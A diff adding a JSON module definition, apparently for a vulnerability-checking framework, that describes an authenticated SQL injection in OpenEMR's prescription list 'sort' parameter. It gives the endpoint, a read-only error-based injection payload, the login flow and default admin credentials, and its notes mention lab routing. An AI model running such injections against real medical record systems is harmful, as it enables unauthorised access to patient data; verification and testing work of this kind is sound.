@@ -1,0 +1,40 @@
+{
+    "cve": "CVE-2026-25746",
+    "edb": "",
+    "module_type": "auxiliary",
+    "name": "OpenEMR prior to 8.0.0 Authenticated SQL Injection in Prescription List sort",
+    "description": "Authenticated SQL injection (CWE-89) in OpenEMR prior to 8.0.0. C_Prescription::list_action (Prescription::prescriptions_factory) concatenates the GET 'sort' parameter into an ORDER BY clause without sanitization, reachable at /controller.php?prescription=&list=&id=<pid>&sort=<inj>. An authenticated user with the patients/rx ACL can inject SQL (error/boolean/time based). Confirmed read-only via a reflected SQL error.",
+    "author": "AMENDER / Rezwanul Haque",
+    "disclosure_date": "2026-02-25",
+    "poc_source": "github",
+    "poc_url": "https://github.com/ChrisSub08/CVE-2026-25746_SqlInjectionVulnerabilityOpenEMR7.0.4",
+    "poc_path": "data/pocs/synth_cve_2026_25746.py",
+    "references": [
+        ["CVE", "2026-25746"],
+        ["CWE", "89"],
+        ["URL", "https://nvd.nist.gov/vuln/detail/CVE-2026-25746"]
+    ],
+    "vuln_class": "sqli",
+    "vuln_endpoint": "/controller.php",
+    "vuln_method": "GET",
+    "csrf": false,
+    "vuln_params": {
+        "prescription": "",
+        "list": "",
+        "id": "1",
+        "sort": "(SELECT 1 FROM amndr_no_such_tbl_x7)"
+    },
+    "auth_endpoint": "/interface/main/main_screen.php?auth=login&site={{site}}",
+    "auth_method": "POST",
+    "confirm_pattern": "SQL Statement failed",
+    "confirm_requires_marker": "amndr_no_such_tbl_x7",
+    "fail_markers": ["login_screen.php", "authentication"],
+    "default_username": "admin",
+    "default_password": "",
+    "default_site": "default",
+    "default_filepath": "",
+    "target_uri": "/",
+    "identity": "admin",
+    "synthesized": true,
+    "_notes": "Routed to 8081 (7.0.4.0): in-range (<8.0.0) full build (8085/8.0.0.0 is a stripped source build). Public PoC ChrisSub08 targets 7.0.4 exactly. GET sort concatenated into ORDER BY; error-based read-only confirm reflecting an injected non-existent table name. Two-phase login (token_main). No CSRF/encounter needed; admin has patients/rx."
+}
